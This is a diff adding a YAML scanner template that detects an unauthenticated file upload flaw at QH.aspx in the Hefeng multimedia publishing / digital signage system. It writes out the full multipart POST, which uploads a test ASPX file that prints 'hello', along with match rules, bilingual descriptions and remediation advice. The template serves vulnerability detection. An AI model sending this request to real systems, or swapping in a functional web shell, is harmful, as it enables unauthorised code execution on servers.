@@ -1,0 +1,94 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0137
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /QH.aspx
+    Headers: 'Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryhbcZX7o0Hw19h3kr'
+    PostData: |-
+      ------WebKitFormBoundaryhbcZX7o0Hw19h3kr
+      Content-Disposition: form-data; name="fileToUpload"; filename="qwe.aspx"
+      Content-Type: application/octet-stream
+
+      <% response.write("hello") %>
+      ------WebKitFormBoundaryhbcZX7o0Hw19h3kr
+      Content-Disposition: form-data; name="action"
+
+      upload
+      ------WebKitFormBoundaryhbcZX7o0Hw19h3kr
+      Content-Disposition: form-data; name="responderId"
+
+      ResourceNewResponder
+      ------WebKitFormBoundaryhbcZX7o0Hw19h3kr
+      Content-Disposition: form-data; name="remotePath"
+
+      /opt/resources
+      ------WebKitFormBoundaryhbcZX7o0Hw19h3kr--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: qwe.aspx
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 和丰多媒体信息发布系统QH.aspx存在文件上传漏洞
+    Description: "```\nPOST /QH.aspx HTTP/1.1\nHost: \nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/114.0\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundaryhbcZX7o0Hw19h3kr\n\n------WebKitFormBoundaryhbcZX7o0Hw19h3kr\nContent-Disposition: form-data; name=\"fileToUpload\"; filename=\"qwe.aspx\"\nContent-Type: application/octet-stream\n\n<% response.write(\"hello\") %>\n------WebKitFormBoundaryhbcZX7o0Hw19h3kr\nContent-Disposition: form-data; name=\"action\"\n\nupload\n------WebKitFormBoundaryhbcZX7o0Hw19h3kr\nContent-Disposition: form-data; name=\"responderId\"\n\nResourceNewResponder\n------WebKitFormBoundaryhbcZX7o0Hw19h3kr\nContent-Disposition: form-data; name=\"remotePath\"\n\n/opt/resources\n------WebKitFormBoundaryhbcZX7o0Hw19h3kr--\n```\n文件上传路径`http://ip/opt/resources/qwe.aspx`\n上传请求里带的文件名是 `qwe.aspx`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。\n本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。"
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 指纹：app="和丰山海-数字标牌"
+  en:
+    Name: Hefeng Multimedia Information Publishing System QH.aspx File Upload Vulnerability
+    Description: "```\nPOST /QH.aspx HTTP/1.1\nHost: \nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/114.0\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundaryhbcZX7o0Hw19h3kr\n\n------WebKitFormBoundaryhbcZX7o0Hw19h3kr\nContent-Disposition: form-data; name=\"fileToUpload\"; filename=\"qwe.aspx\"\nContent-Type: application/octet-stream\n\n<% response.write(\"hello\") %>\n------WebKitFormBoundaryhbcZX7o0Hw19h3kr\nContent-Disposition: form-data; name=\"action\"\n\nupload\n------WebKitFormBoundaryhbcZX7o0Hw19h3kr\nContent-Disposition: form-data; name=\"responderId\"\n\nResourceNewResponder\n------WebKitFormBoundaryhbcZX7o0Hw19h3kr\nContent-Disposition: form-data; name=\"remotePath\"\n\n/opt/resources\n------WebKitFormBoundaryhbcZX7o0Hw19h3kr--\n```\nFile upload path `http://ip/opt/resources/qwe.aspx`\nThe filename carried in the upload request is `qwe.aspx`, **and** the response returns a success status and echoes the filename in the response body → the server is judged to have accepted the upload (most upload endpoints return a file path/URL containing the filename on success).\nThis template only proves that \"the file was accepted\", **which does not mean it is executable** — proving getshell requires additionally visiting the uploaded path (step two), which the corpus does not provide, so it was not generated; if the target echoes the request body verbatim (a form echo page), a false positive will occur; manual verification is required."
+    Solution: Upload endpoints must enforce authentication and perform double validation of extension whitelist + Content-Type; rename uploaded files (do not keep user-supplied filenames) and store them outside the web root; disable script parsing in upload directories (e.g., with Nginx `location ^~ /uploads { }` do not forward to PHP).
+    AffectedProducts: 'Fingerprint: app="和丰山海-数字标牌"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
